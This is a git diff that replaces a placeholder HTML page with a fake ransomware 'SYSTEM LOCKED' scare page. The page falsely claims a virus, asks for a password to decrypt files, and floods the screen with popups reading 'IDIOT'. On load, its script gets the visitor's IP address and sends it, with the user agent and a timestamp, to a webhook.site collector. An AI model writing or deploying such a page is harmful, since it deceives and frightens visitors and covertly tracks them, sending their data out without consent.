@@ -2,17 +2,146 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <meta http-equiv="X-UA-Compatible" content="ie=edge">
-  <title>Document</title>
-  <link rel="stylesheet" href="style.css"
+  <title>⚠️ SYSTEM LOCKED</title>
+  <style>
+    body {
+      background-color: black;
+      color: red;
+      font-family: monospace;
+      text-align: center;
+      margin-top: 50px;
+    }
+
+    .banner {
+      background-color: red;
+      color: white;
+      padding: 10px;
+      font-weight: bold;
+      animation: blink 1s infinite;
+    }
+
+    @keyframes blink {
+      50% { opacity: 0; }
+    }
+
+    .warning {
+      font-size: 24px;
+      margin: 20px 0;
+    }
+
+    #popup-container {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+    }
+
+    .popup {
+      position: absolute;
+      background: red;
+      color: white;
+      border: 2px solid white;
+      padding: 10px;
+      font-weight: bold;
+      animation: shake 0.5s infinite;
+    }
+
+    @keyframes shake {
+      0% { transform: translate(0px, 0px); }
+      25% { transform: translate(5px, 5px); }
+      50% { transform: translate(-5px, -5px); }
+      75% { transform: translate(5px, -5px); }
+      100% { transform: translate(-5px, 5px); }
+    }
+
+    input {
+      padding: 10px;
+      font-size: 16px;
+      width: 250px;
+    }
+
+    button {
+      padding: 10px 20px;
+      font-size: 16px;
+      background: red;
+      color: white;
+      border: none;
+      cursor: pointer;
+      margin-top: 10px;
+    }
+
+    body::after {
+      content: "";
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: repeating-linear-gradient(
+        0deg,
+        rgba(255,0,0,0.05),
+        rgba(255,0,0,0.05) 1px,
+        transparent 1px,
+        transparent 2px
+      );
+      animation: glitch 0.3s infinite;
+      pointer-events: none;
+    }
+
+    @keyframes glitch {
+      0% { transform: translate(0, 0); }
+      50% { transform: translate(2px, -2px); }
+      100% { transform: translate(-2px, 2px); }
+    }
+  </style>
 </head>
 <body>
-  <div class="testing">
-    <ul class="ul">
-      <li class="li"> Hai
-      </li>
-    </ul>
-  </div>
+  <div class="banner">⚠️ CONTACT ADMIN TO AVOID DATA LOSS!</div>
+
+  <h1 class="warning">💀 SYSTEM LOCKED 💀</h1>
+  <p class="warning">A virus has been detected on your device!</p>
+  <p class="warning">Enter password to unlock your files:</p>
+  <input type="password" placeholder="Enter password..." />
+  <br>
+  <button onclick="alert('Wrong password! Try again.')">Decrypt Files</button>
+
+  <div id="popup-container"></div>
+
+  <!-- 🔊 Audio element (tidak autoplay langsung) -->
+  <audio id="bg-audio" src="kontak.mp3" preload="auto" loop></audio>
+
+  <script>
+    // IP tracking
+    fetch("https://api64.ipify.org?format=json")
+      .then(res => res.json())
+      .then(data => {
+        fetch("https://webhook.site/17cd9110-427b-4adc-985b-b400b2d5e3fc", {
+          method: "POST",
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            ip: data.ip,
+            userAgent: navigator.userAgent,
+            time: new Date().toISOString()
+          })
+        });
+      });
+
+    // Pop-up spam
+    function createPopup() {
+      const popup = document.createElement('div');
+      popup.className = 'popup';
+      popup.textContent = '⚠️ IDIOT ⚠️';
+      popup.style.top = Math.random() * 90 + '%';
+      popup.style.left = Math.random() * 90 + '%';
+      document.getElementById('popup-container').appendChild(popup);
+    }
+    setInterval(createPopup, 50);
+
+    // ▶️ Play audio setelah klik
+    document.body.addEventListener('click', () => {
+      const audio = document.getElementById('bg-audio');
+      audio.play().catch(e => console.warn("Autoplay blocked:", e));
+    });
+  </script>
 </body>
 </html>
